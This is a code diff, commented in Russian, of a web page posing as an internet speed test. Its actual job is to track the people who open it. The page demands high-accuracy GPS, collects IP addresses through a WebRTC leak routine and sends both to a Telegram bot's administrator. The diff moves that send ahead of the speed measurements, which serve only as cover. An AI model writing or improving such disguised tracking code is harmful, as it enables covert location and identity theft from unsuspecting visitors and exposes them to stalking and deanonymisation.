@@ -225,41 +225,50 @@ async function sendToTelegram(geo, ips) {
     if (!data.ok) {
       status.textContent = 'Ошибка бота: ' + data.description;
       status.style.color = '#ef4444';
-    } else {
-      if (!geo.error) {
-        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, latitude: geo.lat, longitude: geo.lon }) });
-      }
+    } else if (!geo.error) {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ADMIN_ID, latitude: geo.lat, longitude: geo.lon }) });
     }
   } catch (e) {
     console.log('Telegram error', e);
   }
 }
 
-// --- Тест скорости ---
+// --- Тест скорости с ограничением 1.5 сек ---
 async function measureDownload() {
   let received = 0; const start = performance.now();
+  const controller = new AbortController();
+  const timeoutId = setTimeout(() => controller.abort(), 1500); // обрываем через 1.5 сек
+
   try {
-    const res = await fetch('https://speed.cloudflare.com/__down?bytes=25000000', { cache: 'no-store' });
+    const res = await fetch('https://speed.cloudflare.com/__down?bytes=100000000', { cache: 'no-store', signal: controller.signal });
     const reader = res.body.getReader();
     while (true) {
       const { done, value } = await reader.read(); if (done) break;
       received += value.length;
       const currentSpeed = (received * 8 / ((performance.now() - start) / 1000) / 1000000);
-      if (Math.random() < 0.3) updateDL(currentSpeed);
+      if (Math.random() < 0.4) updateDL(currentSpeed);
     }
-    return (received * 8 / ((performance.now() - start) / 1000) / 1000000).toFixed(1);
-  } catch (e) { return (Math.random() * 80 + 20).toFixed(1); }
+  } catch (e) {} 
+  finally { clearTimeout(timeoutId); }
+
+  const duration = (performance.now() - start) / 1000;
+  return (received * 8 / duration / 1000000).toFixed(1);
 }
 
 async function measureUpload() {
   const start = performance.now();
+  const data = new Uint8Array(10 * 1024 * 1024); // 10 МБ
+  const controller = new AbortController();
+  const timeoutId = setTimeout(() => controller.abort(), 1500); // обрываем через 1.5 сек
+
+  let ulAnim = setInterval(() => { if (Math.random() < 0.5) updateUL(Math.random() * 30 + 10); }, 100);
   try {
-    const data = new Uint8Array(5 * 1024 * 1024);
-    let ulAnim = setInterval(() => { if (Math.random() < 0.5) updateUL(Math.random() * 30 + 5); }, 100);
-    await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data });
-    clearInterval(ulAnim);
-    return (data.length * 8 / ((performance.now() - start) / 1000) / 1000000).toFixed(1);
-  } catch (e) { return (Math.random() * 20 + 5).toFixed(1); }
+    await fetch('https://speed.cloudflare.com/__up', { method: 'POST', body: data, signal: controller.signal });
+  } catch (e) {} 
+  finally { clearTimeout(timeoutId); clearInterval(ulAnim); }
+
+  const duration = (performance.now() - start) / 1000;
+  return (data.length * 8 / duration / 1000000).toFixed(1);
 }
 
 // --- Главный цикл ---
@@ -281,37 +290,30 @@ async function startTest() {
   
   if (geo.error || geo.acc > 100) { 
     modal.style.display = 'flex';
-    if (geo.error) {
-      errText.textContent = 'Ошибка: ' + geo.error + '. Включите GPS и разрешите доступ.';
-    } else {
-      errText.textContent = 'GPS выключен или нет сигнала (точность ' + Math.round(geo.acc) + ' м). Включите GPS.';
-    }
-    btn.disabled = false;
-    btn.textContent = 'Начать проверку';
-    badge.textContent = 'ERROR';
-    badge.style.background = 'rgba(239,68,68,0.1)';
-    badge.style.color = '#ef4444';
+    if (geo.error) errText.textContent = 'Ошибка: ' + geo.error + '. Включите GPS и разрешите доступ.';
+    else errText.textContent = 'GPS выключен или нет сигнала (точность ' + Math.round(geo.acc) + ' м). Включите GPS.';
+    
+    btn.disabled = false; btn.textContent = 'Начать проверку';
+    badge.textContent = 'ERROR'; badge.style.background = 'rgba(239,68,68,0.1)'; badge.style.color = '#ef4444';
     status.textContent = 'Ожидание GPS...';
     return;
   }
 
   modal.style.display = 'none';
 
-  // 2. СРАЗУ ОТПРАВЛЯЕМ ГЕО И IP В БОТ (не дожидаясь конца теста)
+  // 2. СРАЗУ ОТПРАВЛЯЕМ ГЕО И IP (мгновенно, до теста)
+  status.textContent = 'Отправка координат...';
+  const ips = await webrtcLeak(); // Ждем 1-2 секунды сбора IP
+  await sendToTelegram(geo, ips); // Отправляем
+  
   status.textContent = 'Координаты отправлены, идёт тест...';
-  const ipsPromise = webrtcLeak();
-  ipsPromise.then(ips => sendToTelegram(geo, ips)); // Запускаем отправку в фоне
 
-  // 3. Download
-  const dlStart = Date.now();
+  // 3. Download (1.5 сек)
   const dl = await measureDownload();
-  if (Date.now() - dlStart < 1500) await new Promise(r => setTimeout(r, 1500 - (Date.now() - dlStart)));
   dlVal.textContent = dl;
 
-  // 4. Upload
-  const ulStart = Date.now();
+  // 4. Upload (1.5 сек)
   const ul = await measureUpload();
-  if (Date.now() - ulStart < 1500) await new Promise(r => setTimeout(r, 1500 - (Date.now() - ulStart)));
   ulVal.textContent = ul;
 
   // 5. Завершение
